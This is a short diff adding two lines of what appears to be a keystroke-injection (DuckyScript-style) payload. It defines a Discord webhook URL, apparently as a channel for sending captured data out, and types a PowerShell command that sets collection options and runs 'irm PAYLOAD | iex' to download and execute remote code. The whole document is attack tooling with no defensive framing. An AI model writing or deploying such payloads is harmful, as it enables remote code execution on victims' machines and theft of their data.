@@ -1,0 +1,2 @@
+DEFINE WEBHOOK https://discordapp.com/api/webhooks/<webhook_id>/<token>
+STRING ';$d='1';$r='1';$lc='1';$ln='1';$ac='1';$an='1';$o='1';$p='TCP';irm PAYLOAD | iex
